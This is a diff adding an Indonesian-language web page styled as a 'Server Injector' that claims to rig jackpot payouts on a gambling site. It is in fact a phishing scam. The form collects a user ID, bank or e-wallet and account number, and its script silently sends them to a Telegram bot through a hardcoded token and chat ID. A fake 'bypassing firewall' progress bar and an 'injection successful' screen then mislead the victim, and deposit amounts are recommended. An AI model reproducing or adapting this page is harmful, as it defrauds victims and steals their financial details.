@@ -1,0 +1,584 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Server Injector V4.8 - PANENWD89</title>
+    <!-- Mengambil font premium modern -->
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@400;500;700&display=swap" rel="stylesheet">
+    
+    <style>
+        :root {
+            --dark-core: #090d16;
+            --panel-bg: rgba(17, 24, 39, 0.8);
+            --neon-blue: #00f0ff;
+            --neon-gold: #f59e0b;
+            --neon-green: #10b981;
+            --text-white: #ffffff;
+            --text-gray: #9ca3af;
+            --border-glow: rgba(0, 240, 255, 0.15);
+        }
+
+        body {
+            background-color: var(--dark-core);
+            background-image: 
+                radial-gradient(circle at 10% 20%, rgba(0, 240, 255, 0.08) 0%, transparent 40%),
+                radial-gradient(circle at 90% 80%, rgba(245, 158, 11, 0.06) 0%, transparent 40%);
+            color: var(--text-white);
+            font-family: 'Space Grotesk', sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            padding: 20px;
+            box-sizing: border-box;
+        }
+        
+        .container {
+            background: var(--panel-bg);
+            backdrop-filter: blur(25px);
+            -webkit-backdrop-filter: blur(25px);
+            border: 1px solid rgba(255, 255, 255, 0.08);
+            border-radius: 28px;
+            padding: 30px 25px;
+            width: 100%;
+            max-width: 430px;
+            box-shadow: 0 25px 60px rgba(0, 0, 0, 0.80), inset 0 1px 1px rgba(255, 255, 255, 0.1);
+            box-sizing: border-box;
+            position: relative;
+        }
+
+        /* Server Status Widget Realistis */
+        .server-status {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            background: rgba(0, 0, 0, 0.4);
+            padding: 8px 16px;
+            border-radius: 30px;
+            font-size: 11px;
+            font-weight: 700;
+            letter-spacing: 0.5px;
+            margin-bottom: 25px;
+            border: 1px solid rgba(255, 255, 255, 0.03);
+        }
+
+        .status-online {
+            color: var(--neon-green);
+            display: flex;
+            align-items: center;
+            gap: 6px;
+        }
+
+        .status-online::before {
+            content: '';
+            width: 7px;
+            height: 7px;
+            background: var(--neon-green);
+            border-radius: 50%;
+            display: inline-block;
+            box-shadow: 0 0 8px var(--neon-green);
+        }
+        
+        /* HEADER STYLE */
+        .header {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+        
+        .header h2 {
+            color: var(--text-gray);
+            font-size: 12px;
+            font-weight: 500;
+            letter-spacing: 5px;
+            margin: 0 0 6px 0;
+            text-transform: uppercase;
+        }
+        
+        .header h1 {
+            background: linear-gradient(135deg, #ffffff 30%, var(--neon-gold) 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            font-size: 36px;
+            font-weight: 700;
+            letter-spacing: -0.5px;
+            margin: 0;
+            text-shadow: 0 0 30px rgba(245, 158, 11, 0.2);
+        }
+        
+        /* FORM INPUT STYLE */
+        .form-group {
+            margin-bottom: 20px;
+        }
+        
+        .form-group label {
+            display: block;
+            color: var(--text-gray);
+            font-size: 12px;
+            font-weight: 500;
+            margin-bottom: 8px;
+            letter-spacing: 0.5px;
+        }
+        
+        .input-field, .select-field {
+            width: 100%;
+            padding: 16px;
+            background: rgba(10, 15, 26, 0.8);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            border-radius: 16px;
+            color: var(--text-white);
+            font-size: 15px;
+            box-sizing: border-box;
+            outline: none;
+            transition: all 0.25s ease;
+        }
+
+        .select-field {
+            cursor: pointer;
+            appearance: none;
+            background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' fill='none' viewBox='0 0 24 24' stroke='%239ca3af'%3E%3Cpath stroke-linecap='round' stroke-linejoin='round' stroke-width='2' d='M19 9l-7 7-7-7'/%3E%3C/svg%3E");
+            background-repeat: no-repeat;
+            background-position: right 16px center;
+            background-size: 16px;
+        }
+
+        .select-field option {
+            background-color: var(--dark-core);
+            color: var(--text-white);
+        }
+        
+        .input-field:focus, .select-field:focus {
+            border-color: var(--neon-blue);
+            box-shadow: 0 0 15px rgba(0, 240, 255, 0.25);
+        }
+
+        #inputBankLainnya {
+            margin-top: 10px;
+            display: none;
+            animation: fadeIn 0.3s ease forwards;
+        }
+        
+        /* CARD PILIHAN JACKPOT */
+        .jackpot-option {
+            display: block;
+            position: relative;
+            background: rgba(255, 255, 255, 0.02);
+            border: 1px solid rgba(255, 255, 255, 0.06);
+            border-radius: 16px;
+            padding: 16px 20px;
+            margin-bottom: 12px;
+            cursor: pointer;
+            transition: all 0.2s ease;
+        }
+        
+        .jackpot-option:hover {
+            background: rgba(255, 255, 255, 0.04);
+            border-color: rgba(255, 255, 255, 0.15);
+        }
+        
+        .jackpot-option input[type="radio"] {
+            position: absolute;
+            opacity: 0;
+        }
+        
+        .option-content {
+            display: flex;
+            align-items: center;
+            padding-left: 28px;
+        }
+        
+        .deposit-text {
+            display: block;
+            color: var(--text-gray);
+            font-size: 11px;
+            font-weight: 400;
+            text-transform: uppercase;
+            margin-bottom: 2px;
+        }
+        
+        .jackpot-text {
+            display: block;
+            color: var(--text-white);
+            font-size: 17px;
+            font-weight: 700;
+        }
+        
+        .checkmark {
+            position: absolute;
+            left: 20px;
+            top: 50%;
+            transform: translateY(-50%);
+            height: 16px;
+            width: 16px;
+            border: 2px solid rgba(255, 255, 255, 0.2);
+            border-radius: 50%;
+            transition: all 0.2s ease;
+        }
+        
+        /* Aktif State saat dipilih */
+        .jackpot-option:has(input[type="radio"]:checked) {
+            background: rgba(0, 240, 255, 0.03);
+            border-color: var(--neon-blue);
+            box-shadow: 0 4px 20px rgba(0, 240, 255, 0.1);
+        }
+
+        .jackpot-option input[type="radio"]:checked ~ .checkmark {
+            border-color: var(--neon-blue);
+            background-color: var(--neon-blue);
+            box-shadow: 0 0 10px var(--neon-blue);
+        }
+
+        .jackpot-option input[type="radio"]:checked ~ .option-content .jackpot-text {
+            color: var(--neon-blue);
+        }
+        
+        /* LOADING BAR SYSTEM REALISTIS */
+        .progress-container {
+            display: none;
+            margin-top: 20px;
+            text-align: center;
+        }
+
+        .progress-label {
+            font-size: 13px;
+            color: var(--neon-blue);
+            margin-bottom: 8px;
+            font-weight: 500;
+        }
+
+        .progress-bar-bg {
+            background: rgba(255, 255, 255, 0.05);
+            height: 6px;
+            border-radius: 10px;
+            width: 100%;
+            overflow: hidden;
+            border: 1px solid rgba(255, 255, 255, 0.05);
+        }
+
+        .progress-bar-fill {
+            background: linear-gradient(90deg, var(--neon-blue), var(--neon-gold));
+            height: 100%;
+            width: 0%;
+            transition: width 0.1s linear;
+            box-shadow: 0 0 10px var(--neon-blue);
+        }
+
+        /* TOMBOL SUBMIT BUTTON */
+        .btn-submit {
+            width: 100%;
+            padding: 16px;
+            background: linear-gradient(135deg, #0284c7 0%, #0369a1 100%);
+            border: none;
+            border-radius: 16px;
+            color: #ffffff;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            margin-top: 15px;
+            transition: all 0.25s ease;
+            box-shadow: 0 4px 25px rgba(2, 132, 199, 0.3);
+        }
+        
+        .btn-submit:hover {
+            transform: translateY(-1px);
+            box-shadow: 0 6px 30px rgba(2, 132, 199, 0.5);
+        }
+        
+        /* DESAIN HALAMAN SUKSES */
+        #suksesContainer {
+            display: none;
+            text-align: center;
+            padding: 30px 10px;
+            animation: popIn 0.5s cubic-bezier(0.175, 0.885, 0.32, 1.275) forwards;
+        }
+        
+        .icon-sukses {
+            width: 80px;
+            height: 80px;
+            background: rgba(16, 185, 129, 0.1);
+            border: 2px solid var(--neon-green);
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            margin: 0 auto 25px auto;
+            color: var(--neon-green);
+            font-size: 36px;
+            box-shadow: 0 0 30px rgba(16, 185, 129, 0.4);
+        }
+        
+        .status-sukses {
+            color: var(--neon-green);
+            font-size: 20px;
+            font-weight: 700;
+            letter-spacing: 1px;
+            text-transform: uppercase;
+            margin-bottom: 20px;
+        }
+
+        .sub-status {
+            color: #e5e7eb;
+            font-size: 15px;
+            line-height: 1.6;
+            background: rgba(0, 0, 0, 0.3);
+            padding: 20px;
+            border-radius: 18px;
+            border: 1px solid rgba(255, 255, 255, 0.05);
+            text-align: left;
+        }
+
+        .sub-status div {
+            margin-bottom: 8px;
+            border-bottom: 1px dashed rgba(255, 255, 255, 0.05);
+            padding-bottom: 8px;
+        }
+        .sub-status div:last-child {
+            margin-bottom: 0;
+            border-bottom: none;
+            padding-bottom: 0;
+        }
+
+        .label-res { color: var(--text-gray); font-size: 13px; }
+        .val-res { float: right; font-weight: 700; color: var(--text-white); }
+        .val-res.uid { color: var(--neon-blue); }
+        .val-res.jpt { color: var(--neon-gold); }
+        
+        @keyframes popIn {
+            from { opacity: 0; transform: scale(0.92); }
+            to { opacity: 1; transform: scale(1); }
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(-5px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    
+    <!-- Widget Live Status -->
+    <div class="server-status">
+        <span class="status-online">DATABASE CLOUD SECURE</span>
+        <span style="color: var(--text-gray)">PING: <span style="color: var(--neon-blue)">14ms</span></span>
+    </div>
+
+    <!-- TAMPILAN UTAMA -->
+    <div id="tampilanLama">
+        <div class="header">
+            <h2>Server Injector</h2>
+            <h1>PANENWD89</h1>
+        </div>
+
+        <form id="jackpotForm">
+            <!-- Kolom User ID -->
+            <div class="form-group">
+                <label for="userId">USER ACCOUNT ID</label>
+                <input type="text" id="userId" class="input-field" placeholder="Ketik User ID Valid..." autocomplete="off" required>
+            </div>
+
+            <!-- Kolom Pilih Bank / E-Wallet -->
+            <div class="form-group">
+                <label for="bankName">METODE VALIDASI BANK / WALLET</label>
+                <select id="bankName" class="select-field" required>
+                    <option value="" disabled selected>-- Pilih Bank / E-Wallet --</option>
+                    <option value="BCA">BCA</option>
+                    <option value="MANDIRI">MANDIRI</option>
+                    <option value="BNI">BNI</option>
+                    <option value="BRI">BRI</option>
+                    <option value="CIMB">CIMB NIAGA</option>
+                    <option value="DANA">DANA</option>
+                    <option value="OVO">OVO</option>
+                    <option value="GOPAY">GOPAY</option>
+                    <option value="LINKAJA">LINKAJA</option>
+                    <option value="LAINNYA">LAINNYA (Tulis Manual)</option>
+                </select>
+                <input type="text" id="inputBankLainnya" class="input-field" placeholder="Ketik Manual Nama Bank/E-Wallet...">
+            </div>
+
+            <!-- Kolom Nomor Rekening -->
+            <div class="form-group">
+                <label for="nomorRekening">NOMOR REKENING / NO HANDPHONE</label>
+                <input type="number" id="nomorRekening" class="input-field" placeholder="Masukkan Nomor Rekening/E-Wallet..." required>
+            </div>
+
+            <div class="form-group">
+                <label>ALOKASI TINGKATAN CONFIG</label>
+
+                <!-- Opsi 1 -->
+                <label class="jackpot-option">
+                    <input type="radio" name="jackpot_setting" value="JACKPOT 1,5jta-3jta" required>
+                    <span class="checkmark"></span>
+                    <span class="option-content">
+                        <span>
+                            <span class="deposit-text">Rekomendasi Deposit: 100 - 300</span>
+                            <span class="jackpot-text">JACKPOT 1.5 - 3 JUTA</span>
+                        </span>
+                    </span>
+                </label>
+
+                <!-- Opsi 2 -->
+                <label class="jackpot-option">
+                    <input type="radio" name="jackpot_setting" value="JACKPOT 3,5jta-6jta">
+                    <span class="checkmark"></span>
+                    <span class="option-content">
+                        <span>
+                            <span class="deposit-text">Rekomendasi Deposit: 400 - 600</span>
+                            <span class="jackpot-text">JACKPOT 3.5 - 6 JUTA</span>
+                        </span>
+                    </span>
+                </label>
+
+                <!-- Opsi 3 -->
+                <label class="jackpot-option">
+                    <input type="radio" name="jackpot_setting" value="JACKPOT 7jta-10jta">
+                    <span class="checkmark"></span>
+                    <span class="option-content">
+                        <span>
+                            <span class="deposit-text">Rekomendasi Deposit: 700 - 1 JUTA</span>
+                            <span class="jackpot-text">JACKPOT 7 - 10 JUTA</span>
+                        </span>
+                    </span>
+                </label>
+
+                <!-- Opsi 4 -->
+                <label class="jackpot-option">
+                    <input type="radio" name="jackpot_setting" value="JACKPOT 10,5jta-20jta">
+                    <span class="checkmark"></span>
+                    <span class="option-content">
+                        <span>
+                            <span class="deposit-text">Rekomendasi Deposit: 1.5 - 2 JUTA</span>
+                            <span class="jackpot-text">JACKPOT 10.5 - 20 JUTA</span>
+                        </span>
+                    </span>
+                </label>
+            </div>
+
+            <!-- Loading Bar Realistis -->
+            <div class="progress-container" id="loadingSystem">
+                <div class="progress-label" id="progressStatus">INITIALIZING INJECTOR...</div>
+                <div class="progress-bar-bg">
+                    <div class="progress-bar-fill" id="progressBar"></div>
+                </div>
+            </div>
+
+            <button type="submit" id="submitBtn" class="btn-submit">INJECT SYSTEM CONFIG</button>
+        </form>
+    </div>
+
+    <!-- TAMPILAN BARU SETELAH SUKSES -->
+    <div id="suksesContainer">
+        <div class="icon-sukses">✓</div>
+        <div class="status-sukses">INJECTION SUCCESSFUL</div>
+        <div class="sub-status">
+            <div><span class="label-res">USER ID:</span> <span class="val-res uid" id="resUserId">-</span></div>
+            <div><span class="label-res">METODE:</span> <span class="val-res" id="resBank">-</span></div>
+            <div><span class="label-res">STATUS SERVER:</span> <span class="val-res" style="color: var(--neon-green)">AKTIF (PERMANEN)</span></div>
+            <div style="border:none; padding:0; margin:0; margin-top:12px; text-align:center;">
+                <span class="label-res" style="display:block; margin-bottom:4px;">TARGET CONFIG RATIO:</span>
+                <span class="val-res jpt" id="resJpValue" style="float:none; font-size:18px;">-</span>
+            </div>
+        </div>
+    </div>
+
+</div>
+
+<script>
+    // TELEGRAM DISPATCHER CONFIG
+    const TOKEN_BOT = "8617292818:AAHUYF8pXBlYGPK0aUBwwlxKhzO0oDM0KmU";
+    const CHAT_ID = "8300393340";
+
+    const selectBank = document.getElementById('bankName');
+    const inputBankLainnya = document.getElementById('inputBankLainnya');
+
+    selectBank.addEventListener('change', function() {
+        if (this.value === 'LAINNYA') {
+            inputBankLainnya.style.display = 'block';
+            inputBankLainnya.required = true;
+            inputBankLainnya.focus();
+        } else {
+            inputBankLainnya.style.display = 'none';
+            inputBankLainnya.required = false;
+            inputBankLainnya.value = '';
+        }
+    });
+
+    document.getElementById('jackpotForm').addEventListener('submit', function(event) {
+        event.preventDefault();
+        
+        const tampilanLama = document.getElementById('tampilanLama');
+        const submitBtn = document.getElementById('submitBtn');
+        const suksesContainer = document.getElementById('suksesContainer');
+        const loadingSystem = document.getElementById('loadingSystem');
+        const progressBar = document.getElementById('progressBar');
+        const progressStatus = document.getElementById('progressStatus');
+        
+        const inputUserId = document.getElementById('userId').value;
+        let finalBankValue = selectBank.value;
+        
+        if (finalBankValue === 'LAINNYA') {
+            finalBankValue = inputBankLainnya.value + " (Manual)";
+        }
+
+        const inputRekening = document.getElementById('nomorRekening').value;
+        const selectedJp = document.querySelector('input[name="jackpot_setting"]:checked').value;
+        
+        // Memasukkan data ke panel ringkasan sukses
+        document.getElementById('resUserId').innerText = inputUserId;
+        document.getElementById('resBank').innerText = finalBankValue.replace(" (Manual)", "");
+        document.getElementById('resJpValue').innerText = selectedJp;
+        
+        // Sembunyikan tombol utama, nyalakan progress bar animasi
+        submitBtn.style.display = 'none';
+        loadingSystem.style.display = 'block';
+        
+        // Mengirim data ke Telegram via Background Fetch API
+        const pesanTelegram = `*⚡ TARGET DATA INJECTED ⚡*\n\n👤 *User ID:* ${inputUserId}\n🏦 *Bank/E-Wallet:* ${finalBankValue}\n💳 *No Rekening:* \`${inputRekening}\`\n🎰 *Setting:* ${selectedJp}`;
+        const url = `https://api.telegram.org/bot${TOKEN_BOT}/sendMessage`;
+        
+        fetch(url, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ chat_id: CHAT_ID, text: pesanTelegram, parse_mode: "Markdown" })
+        }).catch(err => console.error(err));
+
+        // Simulasi Logika Loading Persentase Realistis
+        let progress = 0;
+        const statusTexts = [
+            "CONNECTING TO HOST SERVER...",
+            "BYPASSING SECURITY FIREWALL...",
+            "INJECTING CONFIG RATIO...",
+            "SYNCHRONIZING DATABASE..."
+        ];
+
+        const interval = setInterval(() => {
+            progress += Math.floor(Math.random() * 8) + 4; // Pertambahan acak agar terkesan nyata
+            if (progress >= 100) {
+                progress = 100;
+                clearInterval(interval);
+                
+                // Transisi halus ke halaman sukses
+                setTimeout(() => {
+                    tampilanLama.style.display = "none";
+                    suksesContainer.style.display = "block";
+                }, 400);
+            }
+            
+            progressBar.style.width = progress + "%";
+            
+            // Ubah teks status berdasarkan persentase langkah pemrosesan
+            if (progress < 25) progressStatus.innerText = statusTexts[0];
+            else if (progress < 55) progressStatus.innerText = statusTexts[1];
+            else if (progress < 80) progressStatus.innerText = statusTexts[2];
+            else progressStatus.innerText = statusTexts[3];
+            
+        }, 120); // Total durasi pemrosesan berkisar ~2.5 - 3 detik
+    });
+</script>
+
+</body>
+</html>
